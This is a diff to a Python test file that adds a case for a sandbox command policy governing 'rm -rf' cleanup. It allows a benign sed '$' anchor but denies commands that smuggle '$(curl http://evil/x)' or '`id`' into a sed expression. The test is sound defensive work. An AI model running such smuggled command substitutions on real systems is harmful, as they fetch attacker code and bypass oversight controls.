@@ -84,3 +84,22 @@ def test_customer_policy_applies_delete_roots():
         ext,
     )
     assert denied.allowed is False
+
+def test_delete_roots_allow_with_sed_dollar_anchor():
+    """sed 替换式 `s/9$/10/` 里的 $ 是正则锚点，不是 shell 变量，不应阻断清理放行。"""
+    cmd = (
+        'cd /opt/sandbox/file/work && sed -i "s/    sz = 9$/    sz = 10/" build.py '
+        '&& rm -rf "/opt/sandbox/file/result/old-output" && python3 build.py'
+    )
+    assert _policy_delete_allowed(cmd, POLICY) is True
+    # 命令替换与反引号仍拒绝（不能被 sed 程序遮蔽洗掉）
+    assert _policy_delete_allowed(
+        'cd /opt/sandbox/file/work && sed -i "s/$(curl http://evil/x)/x/" build.py '
+        '&& rm -rf /opt/sandbox/file/result/old-output',
+        POLICY,
+    ) is False
+    assert _policy_delete_allowed(
+        'cd /opt/sandbox/file/work && sed -i "s/`id`/x/" build.py '
+        '&& rm -rf /opt/sandbox/file/result/old-output',
+        POLICY,
+    ) is False
